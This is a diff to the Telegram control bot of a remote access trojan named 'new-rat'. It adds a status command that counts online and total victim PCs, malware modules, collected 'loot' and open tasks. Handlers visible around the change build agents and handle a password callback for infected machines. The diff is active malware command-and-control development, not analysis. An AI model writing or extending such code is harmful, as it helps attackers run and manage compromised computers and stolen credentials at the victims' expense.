@@ -73,6 +73,7 @@ class Bot:
         return InlineKeyboardMarkup(inline_keyboard=[[
             btn("🖥 Список ПК", "list:0"),
             btn("📦 Собрать агент", "build"),
+            btn("📊 Статус", "status_cb"),
         ]])
 
     def agents_kb(self, rows, page: int, total: int) -> InlineKeyboardMarkup:
@@ -301,6 +302,20 @@ class Bot:
         total = await store.count_agents()
         online = sum(1 for a in await store.list_agents(200) if store.is_online(a["last_seen"]))
         await msg.answer(f"🐀 <b>new-rat</b>\n🟢 {online} / {total} ПК", reply_markup=self.menu())
+
+    async def cb_status(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        st = await store.status_counts()
+        await self.say(cq, f"📊 ПК {st['online']}/{st['total']} · модулей {st['modules']} · "
+                           f"добычи {st['loot']} · задач {st['open_tasks']}")
+
+    async def cmd_status(self, msg: Message) -> None:
+        st = await store.status_counts()
+        await msg.answer(
+            f"📊 <b>new-rat</b> v{html.escape(config.AGENT_VERSION)}\n"
+            f"ПК: {st['online']} онлайн / {st['total']} всего\n"
+            f"модулей {st['modules']} · добычи {st['loot']} · открытых задач {st['open_tasks']}",
+            reply_markup=self.menu())
 
     async def cmd_find(self, msg: Message) -> None:
         parts = (msg.text or "").split(maxsplit=1)
@@ -816,6 +831,7 @@ def build_router(bot: Bot) -> Router:
     r.message(Command("menu"))(bot.cmd_start)
     r.message(Command("list"))(bot.cmd_list)
     r.message(Command("find"))(bot.cmd_find)
+    r.message(Command("status"))(bot.cmd_status)
     r.message(Command("modules"))(bot.cmd_modules)
     r.message(Command("module"))(bot.cmd_module)
     r.message(Command("mdelete"))(bot.cmd_mdelete)
@@ -830,6 +846,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data == "menu")(bot.cb_menu)
     r.callback_query(F.data.startswith("list:"))(bot.cb_list)
     r.callback_query(F.data == "build")(bot.cb_build)
+    r.callback_query(F.data == "status_cb")(bot.cb_status)
     r.callback_query(F.data.startswith("pc:"))(bot.cb_pc)
     r.callback_query(F.data.startswith("info:"))(bot.cb_info)
     r.callback_query(F.data.startswith("pwd:"))(bot.cb_pwd)
